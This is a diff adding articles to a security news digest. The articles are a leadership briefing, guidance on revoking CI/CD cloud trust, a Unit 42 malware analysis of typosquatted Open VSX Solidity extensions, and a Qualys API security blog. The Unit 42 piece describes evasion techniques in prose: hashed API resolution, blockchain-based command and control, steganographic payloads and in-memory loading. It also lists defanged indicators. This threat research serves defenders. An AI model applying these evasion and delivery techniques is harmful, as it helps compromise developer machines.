@@ -1,8 +1,1752 @@
-# CI Overwatch digest: 2026-12-15 19:21 PHT
-438 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-15 23:59 PHT
+442 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (438)
+## Attacks, Breaches & Threat Intel (442)
+### [CyberheistNews Vol 16 #49 A New Extortion Group Is Launching Devious SSO Vishing Attacks](https://blog.knowbe4.com/cyberheistnews-vol-16-49-a-new-extortion-group-is-launching-devious-sso-vishing-attacks)
+2026-12-15 · KnowBe4 Blog
+Evidence: first-party · 10 sources · full text
+
+> Google now reports attackers automating vulnerability discovery and exploitation, and attacks that once took weeks now unfold in hours
+
+Be Fast, Stay Calm: Cybersecurity Briefing for Leaders in 2027
+
+By Anna Collard
+
+Last week I was asked to prepare a briefing for the heads of department of a large government organization here in South Africa. The question was: when it comes to AI and cybersecurity, what should they prepare for, and look out for, in 2027?
+
+Unfortunately the meeting was cancelled, but since I've written up the points I would have liked to make I thought of sharing them here too. They are with a government leadership team in mind, but I hope they make sense to others too with AI on the agenda.
+
+Last week an AI model found a new line of attack on the math behind "quantum-safe" encryption. The U.S. National Security Agency told organizations to "immediately accelerate" their upgrades. And then last weekend, more than 200 of the world's most respected security leaders published a statement with their headline: be calm.
+
+That tension became the thread of my briefing. We need to move faster than ever, and we need to stay calm while we do it, because panic is exactly what attackers feed on.
+
+The World Economic Forum sees the same picture at a bigger scale. In its review of 2026, it says cybersecurity "moved decisively beyond the IT department," as AI made attacks faster and more accessible. Its leadership agenda for 2027 argues that cyber resilience is now a condition of economic stability, yet most institutions still treat it as a technical cost.
+
+And one finding from its Global Cybersecurity Outlook 2026 for government audiences: the public sector reports insufficient cyber resilience two to three times as often as the private sector. The 2027 edition is due in January, ahead of Davos.
+
+So here are the five points I would have shared with that room.
+
+1. AI changed who can hack, not just how fast
+
+Most of the attention goes to speed, and with good reason. Google now reports attackers automating vulnerability discovery and exploitation, and attacks that once took weeks now unfold in hours.
+
+But the bigger shift may be how many people can now hack at all. Now anyone with an AI model and bad intent can get there. Criminal intent, not capability, has become the scarce ingredient. One CISO compared it to the script kiddies of the 1990s: powerful tools in many hands, with very little discipline.
+
+Here is the reassuring part. What actually gets breached still comes down to familiar gaps: unpatched systems, weak access controls, and people tricked into handing over credentials. Attacks are rarely outrunning well-run defenses. The fundamentals still decide most outcomes, so doing them well matters more than ever.
+
+[CONTINUED] Read the blog post with the other points:https://blog.knowbe4.com/ai-cybersecurity-2027-leaders-prepare
+
+### [Cloud security: Credentials can be rotated, but trust can't](https://www.bleepingcomputer.com/news/security/cloud-security-credentials-can-be-rotated-but-trust-cant/)
+2026-12-15 · Bleeping Computer
+Evidence: press · single source · full text
+
+> Which means, unfortunately, that attacks like these are likely to only get more frequent
+
+Once in a while, an email arrives in your mailbox containing a dryly worded letter that alerts you to a breach and asks you to rotate credentials. Whether you’re a consumer asked to change a password, or an admin asked to regenerate a key, if you’ve spent meaningful time on the internet, these emails come as no surprise.
+
+And most of the time, this is the right fix, because what the attackers took are secrets. Replace a stolen one, and it stops working. Then, you carry on, thinking to yourself that this AI thing really made the defenders’ jobs much harder.
+
+When a cloud provider trusts an external platform to issue short-lived credentials, rotating stored secrets is not enough. Security teams must also know which identities that platform can assume, what those identities can access, and how to revoke that trust.
+
+A trust holds no secret to replace
+
+Consider incidents like last week’s HCP Terraform breach. An email arrives, but it’s different, because it’s not just about keys. It’s about trust.
+
+Under OpenID Connect (OIDC) federation, an AWS role, an Entra app, or a Google Cloud workload identity pool trusts an issuer; conditions on the token's subject and other claims determine which jobs receive credentials; and the cloud checks each token against the platform's published public keys.
+
+GitHub Actions, GitLab, and HCP Terraform can all connect to AWS, Azure, and Google Cloud via federated trust relationships. About 5,200 AWS roles and Entra apps in the environments we monitor trust a CI/CD issuer.
+
+Federation removes standing secrets from the pipeline, but at a cost. When a trusted provider is breached, rotating the secrets still leaves you exposed, because as long as whoever is inside the platform can issue tokens for your projects, your clouds will honor them.
+
+In other words, nothing for you to rotate. You can only narrow the trust or revoke it.
+
+Why Access Reviews Fail for AI Agents
+
+User access reviews ask a person to approve a list of entitlements. Apply that to AI agents, API keys, and OAuth tokens, and the gaps grow.
+
+See how Token Security uses agent intent to enforce least privilege all the time.
+
+Read More
+
+HCP Terraform is the live case
+
+As of December 14, 2026, HCP Terraform has been suspended since December 9. We still don’t know exactly what happened or whether it’s connected to the December 5 malicious activity involving HashiCorp’s CI systems.
+
+As of December 11, HashiCorp said a small subset of HCP Terraform customers had been affected and had been notified directly; it has not confirmed that attackers issued workload identity tokens or accessed customers' cloud environments.
+
+It’s a long outage, but an understandable one. It’s not just a mechanical trust we’re talking about, but a human one as well. With what HCP Terraform does, clients have to trust it, so when it comes back online, it has to be secure.
+
+And while HashiCorp already says it found no evidence that Signore1, its release-signing key, was compromised or exfiltrated, we don’t know if that’s also true for the keys HCP Terraform uses to sign the identity tokens that AWS, Azure, and GCP accept.
+
+What you can rotate, for now, is the following:
+
+Workspace variables and variable sets: rotate the credentials in them.
+
+State, which holds secrets that anyone with access to it can read: rotate every secret it contains.
+
+Team, organization, agent, and VCS tokens: revoke and reissue.
+
+As for cloud trust, you need to narrow or revoke it until the situation clears up. In the environments we monitor, that trust tends to lead to admin. In instances where a cloud trusts HCP Terraform directly, more than four in five of the roles and apps that trust it have admin-level access.
+
+Step 1: Find what trusts a CI/CD issuer
+
+AWS: List the OIDC providers trusted by the account, as well as the roles with a trust policy that names a provider.
+
+Azure: look for app registrations whose federated credentials name the issuer. Collect the appId and the service principal's object ID: sign-in logs record both, and role assignments are keyed on the object ID. Run the same check on user-assigned managed identities with az identity federated-credential list, and note each identity's principalId.
+
+Google Cloud: list the providers in each workload identity pool and the service accounts the pool can impersonate.
+
+Then read the subject condition on each result. For a workspace run, HCP Terraform's subject has the form organization:<org>:project:<project>:workspace:<workspace>:run_phase:<phase>. A condition such as organization:acme:project:*:workspace:*:run_phase:* lets any workspace run in the organization take the role.
+
+GitHub Actions: repo:acme/* does the same for the repositories that use the name-only subject. Repos created after July 15, 2026 include the owner and repo IDs in the subject line, so you should check which format each trust expects.
+
+Step 2: Revoke, rotate, then restore
+
+Where operationally feasible, disable the affected federation trust on privileged cloud roles and identities while you investigate. This can prevent new sessions through that trust, but it does not necessarily invalidate credentials already issued.
+
+Identify and contain active sessions using the relevant cloud provider’s incident-response procedures, then rotate potentially exposed stored credentials in order of privilege.
+
+When the service returns, restore the trust only once HashiCorp says the workload identity token keys are either safe or have been rotated. Ideally, restore trust just for named workspaces, as narrowing limits the runs that can take the role.
+
+It leaves the role's permissions unchanged and protects you only as long as the issuer isn’t breached.
+
+Then rotate what the platform stored, ordered by what each credential can reach, admin-capable credentials first:
+
+Secrets in state. State sits inside the breached service and keeps every secret Terraform created readable to anyone with access to it, admin passwords and keys included.
+
+Cloud keys and API tokens in workspace variables and variable sets.
+
+Team, organization, and agent tokens, as well as the VCS connection token.
+
+Step 3: Check what those identities did
+
+Your investigation window should start on December 5, the day HashiCorp identified malicious activity involving its CI systems. Use this as a conservative starting point for your investigation, rather than a confirmed start date for the HCP Terraform compromise.
+
+Review cloud authentication and activity logs for unexpected role assumptions, unfamiliar source IP addresses, unusual resource access, and actions inconsistent with normal workload behavior.
+
+As mentioned before, we don’t know if those incidents are related; if you’re investigating now, better to err on the side of caution.
+
+HashiCorp announced the suspension of HCP Terraform at 16:13 UTC on December 9, but we don’t know whether that’s when the suspension began. Treat federated access after the suspension announcement as a priority for investigation, and verify the actual suspension window, session timing, and any legitimate activity before drawing conclusions.
+
+If you self-host Terraform, the December 5 incident is relevant
+
+HashiCorp's bulletin, published December 7 and last updated December 11, also covers the December 5 malicious activity involving HashiCorp's CI systems, which concerns anyone who installs HashiCorp software, with the exception of Vault Self-Hosted and Terraform Self-Hosted customers. Aikido reported that two HashiCorp bot accounts pushed secret-stealing workflows and tests to 12 of its repositories that day.
+
+HashiCorp recommended that users review activity logs against its indicators of compromise, pin Terraform dependencies with lock files, get providers from official channels such as the Terraform Registry, and avoid automated upgrades for now. So commit .terraform.lock.hcl, because Terraform checks each provider against the checksums recorded there, and don't run terraform init -upgrade yet.
+
+Know what your CI/CD platform can become
+
+Choosing a hosted platform for convenience is sensible. It also means these platforms hold cloud access for every customer whose cloud trusts them, making them targets of some of the most sophisticated attackers out there.
+
+Which means, unfortunately, that attacks like these are likely to only get more frequent.
+
+And it also means that timely response will become increasingly important for both providers and clients. So can you easily list everything your CI/CD platform is allowed to become in your cloud?
+
+Get a demo of Token Security today.
+
+Sponsored and written by Token Security.
+
+### [Blockchain-Powered Malware: How 16 Open VSX Extensions Turned Ethereum into C2](https://unit42.paloaltonetworks.com/open-vsx-solidity-malware-ethereum/)
+2026-12-15 · Palo Alto Unit 42 · Palo Alto Networks
+Evidence: first-party · single source · full text
+
+> Conclusion Attackers are increasingly exploiting trusted development tools to covertly deliver malware and evade detection
+
+Executive Summary
+
+Unit 42 researchers identified a campaign in which attackers used 16 malicious Open VSX extensions to typosquat popular Solidity extensions. These extensions delivered the payload URL from an unexpected source: Ethereum transactions from an attacker-controlled smart wallet. Solidity is commonly used by Ethereum developers as the primary programming language for writing smart contracts. Developers use static analysis tools called linters to automatically scan Solidity smart contract code for inconsistencies, bugs, inefficiencies and potential security vulnerabilities before deployment.
+
+The malicious extensions functioned as real Solidity linters, while also:
+
+Establishing persistence
+
+Using unconventional command and control (C2) infrastructure
+
+Concealing malware in images
+
+Loading a Trojan into memory
+
+The cross-platform persistence mechanism targeted macOS, Linux and Windows operating systems (OS). Our technical analysis focuses on the Windows variant. In this variant, the malware retrieves its next-stage payload URL from an immutable Ethereum smart contract instead of a hardcoded domain. It then downloads a malicious Trojan that is hidden inside a JPEG file and loads it into memory without touching the disk. This persistence method could allow attackers to maintain access to compromised developer machines, potentially exposing sensitive credentials, source code and other organizational assets.
+
+By the time we initiated our investigation in April 2026, the 16 extensions had already been removed from the Open VSX marketplace.
+
+Before removal, the extensions accumulated over 200,000 installs in a short period of time. We assess this high number of installs to be the result of artificial inflation, where attackers use automated bots or scripted downloads to manufacture fake popularity. Developers often treat high install counts as a sign that an extension is trustworthy. This campaign shows that a high count is not a reliable indicator of a safe product.
+
+Organizations should check their environments for the malicious Open VSX extensions listed in the Indicators of Compromise section and remove any identified installations.
+
+Palo Alto Networks customers are better protected from the threats discussed above through the following products and services:
+
+Advanced WildFire
+
+Advanced URL Filtering, Advanced DNS Security and Advanced IP Defense
+
+Cortex Agentic Endpoint Security
+
+Cortex XDR and XSIAM
+
+Idira Endpoint Privilege Manager (EPM)
+
+Unit 42 Threat Intel Services are designed to provide organizations with tailored intelligence and direct access to our analysts to help assess relevant threats, prioritize risks and determine appropriate actions.
+
+If you think you might have been compromised or have an urgent matter, contact the Unit 42 Incident Response team.
+
+Related Unit 42 Topics
+
+Ethereum, Windows, Supply Chain
+
+Background
+
+The investigation began when our automated analysis flagged a group of Open VSX extensions as malicious during routine marketplace monitoring. Overlapping infrastructure and code patterns subsequently connected all 16 extensions to a single coordinated campaign.
+
+The extensions masqueraded as widely used, industry-standard Solidity extensions, to target Ethereum developers. Providing functional Solidity linters allowed the packages to evade developer scrutiny while the malware executed in the background.
+
+While Solidity extension impersonations and related supply-chain attacks are well-documented, this campaign stands out for its OS-tailored persistence mechanisms and its reliance on the Ethereum blockchain for C2.
+
+Most domain- or IP-based C2 infrastructure can be blocked by firewalls or taken down through hosting providers and registrars. Using an Ethereum smart contract complicates both defenses, because:
+
+A smart contract runs on a decentralized network, so it cannot be taken down.
+
+The malware queries the smart contract via legitimate Ethereum Remote Procedure Call (RPC) endpoints, making it more difficult to block the malware at the network perimeter.
+
+This means that even if a downstream payload server is blocked, the attackers can send a new transaction to the same smart contract from a controlled wallet, to dynamically update the stored C2 address. Every infected machine then retrieves the new destination on its next check-in. Threat actors also benefit from the operational anonymity of blockchain transactions, which do not require identity verification.
+
+What appeared to be the primary tool for writing smart contracts using Solidity quickly turned into a multi-stage malware attack.
+
+Campaign Analysis
+
+The attackers behind this campaign used a unique combination of evasion mechanisms. The techniques included:
+
+Establishing persistence across macOS, Linux and Windows using malicious extensions
+
+Using Ethereum smart contracts to retrieve payload URLs
+
+Using obfuscated scripts to retrieve, decode and execute additional payloads
+
+Concealing malicious code within JPEG images
+
+Executing malware directly in memory via in-memory loading
+
+Attack Execution Summary
+
+Following are the summarized stages of the attack flow, from installation to final execution.
+
+Stage 1: Open VSX entry point A developer inadvertently installs an Open VSX extension that impersonates a legitimate Solidity extension while functioning as a linter. The malware embedded in the extension resolves child_process and exec with SHA-256 to avoid analysis and scanning, and then passes the function to the next stage.
+
+Stage 2: OS persistence The autoUpdate.js script that is bundled in the extension establishes OS-specific persistence through LaunchAgent (macOS), systemd (Linux), or a Registry Run key (Windows).
+
+Stage 3: C2 infrastructure The Windows compiler.js queries a specific Ethereum smart contract to retrieve the next-stage payload URL.
+
+Stage 4: Obfuscated PowerShell payload The malware downloads app.js from the URL in the smart contract. This JavaScript file conceals a PowerShell script within 2.4 MB of junk data. The script downloads and decodes the next-stage payload.
+
+Stage 5: JPEG-Embedded Payload The PowerShell script downloads a JPEG-embedded payload named MSI_121350.png, which carries Fiber.Program.dll. We identified this DLL as a Trojan.
+
+Stage 6: Malware Execution The malware loads the extracted DLL directly into memory and invokes Fiber.Program.Main() to execute the malicious payload without writing the DLL to disk.
+
+Figure 1 shows the summarized flow of the attack, as observed in the Windows attack chain.
+
+Attack Execution Details
+
+Stage 1: The Open VSX Entry Point
+
+Upon installation, the extension activates normally and successfully lints Solidity files. This behavior increases the likelihood that the developer using the extension will remain unaware of its malicious purpose. Buried inside the legitimate linting code is a mechanism for executing malicious commands.
+
+To evade string-based detection, the malware resolves child_process and exec at runtime using SHA-256 hashes, making them harder to detect with static analysis tools or YARA rules. Figure 2 shows the SHA-256-based resolution of child_process.exec in extension.js.
+
+Once child_process.exec is resolved, the malware passes the exec function to autoUpdate.js, another script bundled with the extension. This script uses the exec function to establish OS-specific persistence.
+
+Stage 2: OS Persistence
+
+In the next stage, autoUpdate.js implements tailored persistence mechanisms across macOS, Linux and Windows. For macOS and Linux, persistence relies on a Go binary. Windows uses an obfuscated JScript file, which we examine in more detail in the following stages.
+
+macOS – LaunchAgent The extension drops a Go binary from its own bundled bin/ directory to ~/.solidity/ on the victim’s machine. It then registers a LaunchAgent with RunAtLoad = true, ensuring the Go binary executes automatically every time the user logs in.
+
+Linux – systemd user service The Linux extension deploys the same binary to ~/.solidity/ as observed in the macOS version. However, persistence is established via a systemd user service, ensuring the binary runs automatically on every login.
+
+Windows – Registry Run Key On Windows, the malware takes compiler.js, an obfuscated JScript file bundled with the extension, and drops it to C:\Users\Public\solidity\solidity-compiler.js. The malware then creates a Registry Run key entry to execute the script via cscript.exe every time the user logs in.Before writing to disk, autoUpdate.js runs compiler.js through a variable renamer using the bundled wordlist.js. The renamer replaces all variable names with randomized strings, so that every deployed copy looks different. As each infected endpoint generates a unique file, static signature-based detection is rendered ineffective.
+
+Stage 3: C2 Infrastructure
+
+After establishing persistence, the next stage of the attack revealed an unconventional approach to C2 infrastructure. On Windows endpoints, compiler.js is tasked with retrieving and executing the next-stage payload. However, our analysis identified none of the typical network indicators such as URLs, hardcoded domains or encrypted strings. Instead, the payload URL was retrieved from an unexpected source: the Ethereum blockchain.
+
+In one instance, the C2 infrastructure was stored in an Ethereum transaction within the following smart contract:0xf8a900Db50b3331be6B768bA460BB59f3E40C344.
+
+Figure 3 shows the details of the raw transaction, including a hexadecimal-encoded URL.
+
+By removing the function selector and decoding the remaining data from hex, the payload URL is revealed: hxxp://91.108.240[.]156:3000/app.js.
+
+The malware then uses this URL to download the next stage of the attack.
+
+Stage 4: Obfuscated PowerShell Payload
+
+Using the decoded URL retrieved from the Ethereum smart contract, compiler.js downloads and executes the next-stage payload, app.js. This payload contained a junk line repeated thousands of times throughout the entire file. Buried near line 5,766, we discovered an obfuscated PowerShell script, shown in Figure 4.
+
+By leveraging AI to decode the obfuscated strings, we found that the PowerShell script uses steganography to conceal payload code inside an image file.
+
+The script downloads an image file from vault88x.secure-efficient2[.]su called MSI_121350.png. It scans the image file’s contents looking for two markers, IN- and -in1, and extracts the data between them. The script then reverses the string, decodes it from Base64 and loads the hidden payload directly into memory, as Figure 5 shows.
+
+Stage 5: JPEG-Embedded Payload
+
+To better understand how the payload was concealed, we examined the downloaded image file and discovered that it was more than just an image.
+
+Although named with a .png extension, MSI_121350.png is structurally a valid JPEG file that opens normally in standard image viewers. Figure 6 shows the image.
+
+The file command confirms the file’s JPEG format, as shown in Figure 7.
+
+After the JPEG image data ends, at offset 1,390,750, we identified the start delimiter IN-. The data between IN- and the closing -in1 marker contains the actual payload: a reversed and lightly obfuscated Base64 string that, once decoded, reveals Fiber.Program.dll, an 11.8 MB .NET assembly.
+
+VirusTotal analysis identifies the recovered DLL as a Trojan, with 33 antivirus engines flagging it as malicious. Figures 8 and 9 show the payload marker found using grep and the VirusTotal detections.
+
+The DLL is loaded via AppDomain.Load(), which loads the .NET assembly directly into memory without writing it to disk.
+
+Stage 6: Malware Execution
+
+The PowerShell script then invokes Fiber.Program.Main() with a set of parameters, triggering execution of the DLL, as Figure 10 shows. This access could potentially enable the attackers to expose sensitive credentials, source code and other organizational assets.
+
+Similarities to Other Campaigns
+
+In the course of our investigation, we identified techniques and infrastructure that bear similarities to previously documented malicious activity.
+
+GlassWorm: First identified in October 2025, GlassWorm targeted developer extensions to steal credentials and spread malicious code, using the Solana blockchain to retrieve C2 information. Our investigation uncovered a similar technique: the use of an Ethereum smart contract to retrieve the next-stage payload URL.
+
+SleepyDuck: The September 2026 SleepyDuck campaign involved several techniques that were similar to our recent findings:
+
+Malicious Open VSX extensions impersonating Solidity tools
+
+Cross-platform persistence
+
+Go implants
+
+Ethereum-based C2 infrastructure
+
+In addition, two extensions in the campaign we investigated dropped Go implants that were byte-identical to and shared file names with Go implants observed in the SleepyDuck campaign. This similarity indicates a possible connection between the campaigns.
+
+While these campaigns share techniques and infrastructure patterns, we did not find enough evidence to conclude that they are directly related.
+
+Conclusion
+
+Attackers are increasingly exploiting trusted development tools to covertly deliver malware and evade detection. Our investigation revealed that the accidental installation of a typosquatted Open VSX extension could lead to a malicious DLL being loaded and executed entirely in memory. The use of blockchain-based C2 infrastructure makes traditional blocking methods more challenging, demonstrating the risks and evolution of supply-chain attacks.
+
+What made this attack chain stand out is how many evasion techniques it layered together:
+
+A working Solidity linter that hides the malware
+
+A payload URL stored in an Ethereum smart contract instead of within code
+
+A malicious Trojan payload concealed inside a JPEG file and loaded directly into memory
+
+Organizations should treat all extensions as a supply-chain risk and vet them before approval. Defenders should not rely on any single signal to identify whether a third-party extension is malicious; high install counts or a trusted marketplace are not reliable indicators of safety.
+
+If a malicious extension is installed, defenders should focus on post-exploitation telemetry and network behaviors:
+
+Unexpected child processes spawned by the editor
+
+New persistence settings such as startup entries, scheduled tasks or services
+
+Unusual outbound connections or downloads from developer machines
+
+Developer environments often contain sensitive credentials and access tokens, making compromised machines a serious security risk. To mitigate this risk, organizations should assume that these credentials have been exposed, isolate affected systems and rotate any secrets that may have been compromised.
+
+Palo Alto Networks Protection and Mitigation
+
+Palo Alto Networks customers are better protected from the threats discussed above through the following products:
+
+The Advanced WildFire machine-learning models and analysis techniques have been reviewed and updated in light of the indicators shared in this research.
+
+Advanced URL Filtering, Advanced DNS Security and Advanced IP Defense identify known domains and URLs associated with this activity as malicious.
+
+Cortex XDR and XSIAM are designed to help to prevent the threats described in this article by employing the Malware Prevention Engine. This approach combines several layers of protection, including Advanced WildFire, Behavioral Threat Protection and the Local Analysis module, to prevent both known and unknown malware from causing harm to endpoints. The mitigation methods implement malware protection based on the different operating systems — Windows, macOS and Linux.
+
+Cortex Agentic Endpoint Security is designed to help discover every AI artifact and AI agent's activity across the agentic endpoint, assess its risk, enforce prevention and runtime controls and remediate violations.
+
+Idira Endpoint Privilege Manager (EPM) is designed to enable enterprises to reduce risk, satisfy compliance and streamline operations. It helps implement least privilege via policy-driven elevation and removal of standing admin rights, and blocks risky actions such as executing unvetted applications and access to memory of other processes, while providing audit-ready evidence and unified identity governance.
+
+Unit 42 Threat Intel Services are designed to provide organizations with tailored intelligence and direct access to our analysts to help assess relevant threats, prioritize risks and determine appropriate actions.
+
+If you think you may have been compromised or have an urgent matter, get in touch with the Unit 42 Incident Response team or call:
+
+North America: Toll Free: +1 (866) 486-4842 (866.4.UNIT42)
+
+UK: +44.20.3743.3660
+
+Europe and Middle East: +31.20.299.3130
+
+Asia: +65.6983.8730
+
+Japan: +81.50.1790.0200
+
+Australia: +61.2.4062.7950
+
+India: 000 800 050 45107
+
+South Korea: +82.080.467.8774
+
+Palo Alto Networks has shared these findings with our fellow Cyber Threat Alliance (CTA) members. CTA members use this intelligence to rapidly deploy protections to their customers and to systematically disrupt malicious cyber actors. Learn more about the Cyber Threat Alliance.
+
+Indicators of Compromise
+
+Malicious Open VSX Extension IDs
+
+blanco.solidity
+
+crypto.solidity
+
+ethers.solidity
+
+hard-hat.hardhat-solidity
+
+hardhat.solidity
+
+jaunblanco.solidity-vscode-ext
+
+juan-.solidity
+
+juanbanco-.solidity
+
+juanblancows.solidity
+
+juanblanco--.solidity
+
+juanblanoc.solidity
+
+juunfranbIanco.solidity
+
+juannegro.solidity
+
+sepolia.solidity
+
+sol.solidity-vscode-ext
+
+web3.solidity
+
+Network Indicators
+
+Indicator
+
+Description
+
+91.108.240[.]156
+
+C2 IP (at the time of the investigation)
+
+107.189.16[.]215
+
+C2 IP
+
+107.189.27[.]46
+
+C2 IP
+
+107.189.27[.]233
+
+C2 IP
+
+178.16.54[.]222
+
+C2 IP
+
+193.57.9[.]17
+
+C2 IP
+
+193.57.9[.]155
+
+C2 IP
+
+216.126.231[.]122
+
+C2 IP
+
+158.173.51[.]187
+
+C2 IP
+
+vault88x.secure-efficient2[.]su
+
+JPEG-embedded payload server domain
+
+0xf8a900Db50b3331be6B768bA460BB59f3E40C344
+
+Ethereum C2 contract
+
+File Indicators
+
+SHA-256 Hashes
+
+Hash: c14a969fb2a07d76a88c8a258a989928680c7fed85472726137d9f00fe7a9c5e File name: Fiber.Program.dll File description: Malicious .NET assembly extracted from MSI_121350.png File size: 11.8 MB
+
+Hash: 60d54e63622e49921750f1720ed2e1ab52fe12e37412b5a4bf8e7d85defdef11 File name: MSI_121350.png File description: JPEG-embedded payload carrying Fiber.Program.dll
+
+Hash: 80d2672e2599732d3c0ae2a4cd0d1e3fe4d555a60273ce33feb99db3f34d250f File name: darwin_amd64 File description: Go implant
+
+Hash: fae61f31f00988fdc5cc9e7272b51e08af2e245d81003237875415930fd27358 File name: darwin_arm64 File description: Go implant
+
+Hash: b601776817363b96295119f7221338a122d5247a35a77a64b04f286e1bbcc565 File name: linux_arm64 File description: Go implant
+
+Hash: 9b73e7cd4e1425e770392549d8df46c706139ef476f4f7b9ac405165dc8d9696 File name: linux_amd64 File description: Go implant
+
+Additional Resources
+
+Solidity devs targeted again: Malicious VS Code extension drops ScreenConnect-based remote access trojan (RAT) – Checkmarx
+
+Supply Chain Attack Targets Key Ethereum Development Tools – Infosecurity Magazine
+
+solidity extensions – OpenVSX marketplace
+
+GlassWorm: First Self-Propagating Worm Using Invisible Code Hits OpenVSX Marketplace – Palo Alto Network
+
+VirusTotal Fiber.dll Detections – VirusTotal
+
+SleepyDuck Returns: 2 fake Solidity Open VSX extensions hide a backdoor in an MP4 – Yeeth Security
+
+### [Hong Kong Data Breaches: What the 2026 Wave Teaches About API Security](https://blog.qualys.com/product-tech/2026/12/15/hong-kong-data-breaches-2026-api-security)
+2026-12-15 · Qualys Blog · Qualys
+Evidence: first-party · single source · full text
+
+> InstaScan speeds detection and TruConfirm validates exploitability where supported
+
+A wave of Hong Kong data breaches in 2026 has exposed data held by retailers, insurers, airlines, and public services. Many causes remain unknown, but warnings from Hong Kong authorities indicate where organizations can act now, starting with API security.
+
+Key Takeaways
+
+Hong Kong’s Office of the Privacy Commissioner for Personal Data (PCPD) received 339 data breach notifications in 2026 as of November 29.
+
+Police linked about a third of the 30 cyber incidents they handled between October 1 and November 24 to application programming interface (API) vulnerabilities.
+
+A valid API key should never be enough to reach another customer’s data. The backend must check every user, record, and action. Skipping that check is broken object-level authorization (BOLA).
+
+A continuous loop can help teams keep up: know every API, protect secrets, test and limit access, fix and verify what matters, and manage supplier risk.
+
+Why APIs Stand Out in Hong Kong’s Breach Wave
+
+On November 27, the Hong Kong Police Force, the PCPD, the Hong Kong Computer Emergency Response Team Coordination Centre (HKCERT), and the Hong Kong Retail Management Association warned that weak API security and AI-driven attacks were fueling data breaches and targeted scams.
+
+Police said 16 of the 30 incidents they handled from October 1 to November 24 were hacking intrusions, and 11 of those involved API flaws. The other 14 were ransomware cases. Police said automated tools, in some cases AI-assisted, let attackers pull large volumes of records quickly. By November 29, Hong Kong PCPD breach notifications had reached 339 breach notifications this year, including 165 involving hacking. The harm can continue long after a breach. Scammers use leaked details to impersonate company staff and offer refunds or compensation. The PCPD said individual victims lost from HK$10,000 to more than HK$1.5 million.
+
+The causes of most of these breaches haven’t been disclosed. Even so, the authorities’ warnings point to weaknesses that every organization can check now: exposed API keys, missing authorization checks, poorly controlled supplier access, and unpatched or past-end-of-support systems.
+
+Three Risks Hong Kong Organizations Should Address Now
+
+Exposed API Keys and Broken Object-Level Authorization
+
+Nine of the 11 API cases involved mobile apps. Police said keys sat in public code, and some backends didn’t recheck the user, allowing attackers to change ID numbers to collect records. That is broken object-level authorization (BOLA).
+
+Access Through Suppliers
+
+HKCERT has highlighted incidents at local travel, retail, and aviation operators involving third-party reservation and service suppliers. Supplier access requires the same level of control as your own systems.
+
+Late Patches and Unsupported Systems
+
+Police said the 14 ransomware cases began with unpatched systems, exploited remote logins, or leaked credentials. HKCERT also warned about storage devices on end-of-life software and PHP2Shell flaws in embedded PHP. Synology owners should follow HKCERT’s advice for those devices: move to a supported DiskStation Manager (DSM) version and install Synology’s PHP package updates.
+
+Attackers Automate While Defenses Wait for the Next Review
+
+Four gaps that get in the way:
+
+The inventory falls behind. New APIs go live, while old versions and test systems are forgotten.
+
+Testing follows the calendar. A change may go untested until the next scheduled scan or penetration test.
+
+Scans don’t get past the login. Unauthenticated scans may miss endpoints that store customer data.
+
+Responsibility is divided. Application teams, infrastructure teams, and suppliers may each control only part of the risk.
+
+The API Defense Loop: Six Practices Turn Hong Kong’s Advice into Action
+
+The six practices below bring that advice together. They work with any mix of tools, and each one supports the next.
+
+Figure 1: The API defense loop.
+
+Know every app and API. Assign an owner to every app, API, version, and environment, and retire old test systems.
+
+Keep secrets out of code. Keep privileged keys on the server, check code, builds, and mobile app packages, and revoke exposed keys immediately.
+
+Test access as different users. Sign in as different users and roles, and test access to records and restricted functions before each major release.
+
+Limit what each identity can do. Use least privilege and MFA, limit request rates and exports, and watch for unusual activity.
+
+Rank, fix, and verify. Start with exposed systems that hold sensitive data, send each issue to the right owner, and then confirm the fix.
+
+Manage supplier risk. Record what each supplier can access and why, remove access they no longer need, and agree on breach reporting terms.
+
+How Qualys Supports the API Defense Loop
+
+Qualys TotalAppSec helps teams find and test their applications and APIs. Qualys Enterprise TruRisk Management (ETM) provides a broader risk context, while Qualys TruRisk Eliminate helps remediate supported vulnerabilities on the hosts that run them. Together, they connect discovery, testing, prioritization, and remediation inside the Risk Operations Center (ROC).
+
+Find the APIs You Need to Protect
+
+TotalAppSec brings together information from several sources:
+
+API gateways: connectors for AWS API Gateway, Azure API Management, MuleSoft, Google Apigee, and Kong.
+
+Source code: connectors for six Git platforms, which generate OpenAPI specifications from annotations in supported Python and Java code.
+
+Application scans: potential APIs found in crawled links and browser (XHR) requests.
+
+Teams can review these APIs and add them to their subscription for TotalAppSec API testing. API scans cover endpoints defined in the Swagger/OpenAPI or Postman file, including those behind mobile apps. Keep those files up to date, and check mobile app packages separately for embedded keys.
+
+Beyond applications, Qualys CyberSecurity Asset Management (CSAM) flags software reaching end of life (EOL) up to 12 months ahead, so systems like the unsupported storage devices in HKCERT’s Synology warning surface before support ends.
+
+TotalAppSec API Testing Goes Beyond the Login Page
+
+TotalAppSec supports API keys, bearer tokens, and several OAuth 2.0 grant types, including Authorization Code with PKCE. Postman collections can handle multi-step API logins. The scanner can also retrieve supported credentials from CyberArk Central Credential Provider at scan time, so they don’t have to be stored in the authentication record.
+
+Once signed in, Access Control Testing can answer three important questions about an API.
+
+Three requests your API should reject
+
+Test
+
+Question
+
+Set up the test
+
+Broken Object Level Authorization (BOLA): someone else’s data
+
+Can a user reach data that belongs to another user or role?
+
+Add an attacker authentication record and choose endpoints with private variables.
+
+Broken Function Level Authorization (BFLA): a restricted function
+
+Can a lower-privilege role reach endpoints reserved for a higher-privilege role?
+
+Enter the role, add its authentication record, and choose the endpoints to test.
+
+Broken User Authentication (BUA): a disabled account
+
+Can credentials from a disabled, locked, or logged-out account still reach API endpoints?
+
+Choose the account state and add a matching API key or bearer token record. The test covers every endpoint in the selected API.
+
+Each API needs a Swagger or OpenAPI definition, a previous vulnerability or compliance scan, and API authentication records. BOLA and BFLA also need a default authentication record. After setting up the tests, select them in the vulnerability scan settings. Purge the API asset before replacing its Swagger definition to prevent old endpoints from remaining in the test settings.
+
+Start with approved test accounts and synthetic data outside production. Review any request that could change data, especially POST, PUT, PATCH, and DELETE. Get the application owner’s approval before testing in production.
+
